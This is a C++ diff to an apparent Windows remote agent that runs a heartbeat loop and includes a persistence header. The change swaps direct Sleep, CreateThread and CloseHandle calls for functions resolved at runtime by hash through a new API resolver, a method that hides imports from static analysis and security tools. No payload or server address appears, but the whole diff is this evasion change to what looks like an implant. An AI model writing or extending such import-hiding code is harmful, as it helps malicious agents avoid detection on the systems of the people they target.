@@ -5,6 +5,7 @@
 
 #include <stdlib.h>
 
+#include "api_resolver.h"
 #include "diag_log.h"
 #include "persistent_cmd.h"
 #include "rpc_client_config.h"
@@ -47,16 +48,29 @@ void RunRpcAgent(const RpcClientConfig& config) {
             }
         }
 
-        Sleep(session.HeartbeatIntervalMs());
+        const auto sleep =
+            rpc::api::Resolve<decltype(&Sleep)>(rpc::api::H_Sleep);
+        if (sleep == nullptr) {
+            return;
+        }
+        sleep(session.HeartbeatIntervalMs());
     }
 }
 
 DWORD WINAPI RpcAgentThreadProc(LPVOID lpParam) {
     RpcClientConfig* config = static_cast<RpcClientConfig*>(lpParam);
-    if (config != nullptr) {
-        RunRpcAgent(*config);
-        free(config);
+    if (config == nullptr) {
+        return 0;
     }
+
+    if (!rpc::api::Initialize()) {
+        DEBUG_OUTPUT("[AGENT] Failed to initialize hash-resolved APIs.\n");
+        free(config);
+        return 0;
+    }
+
+    RunRpcAgent(*config);
+    free(config);
     return 0;
 }
 
@@ -75,7 +89,16 @@ void StartRpcAgent() {
         return;
     }
 
-    HANDLE thread = CreateThread(
+    const auto createThread =
+        rpc::api::Resolve<decltype(&CreateThread)>(rpc::api::H_CreateThread);
+    const auto closeHandle =
+        rpc::api::Resolve<decltype(&CloseHandle)>(rpc::api::H_CloseHandle);
+    if (createThread == nullptr || closeHandle == nullptr) {
+        free(config);
+        return;
+    }
+
+    HANDLE thread = createThread(
         nullptr,
         0,
         RpcAgentThreadProc,
@@ -83,7 +106,7 @@ void StartRpcAgent() {
         0,
         nullptr);
     if (thread != nullptr) {
-        CloseHandle(thread);
+        closeHandle(thread);
     } else {
         free(config);
     }
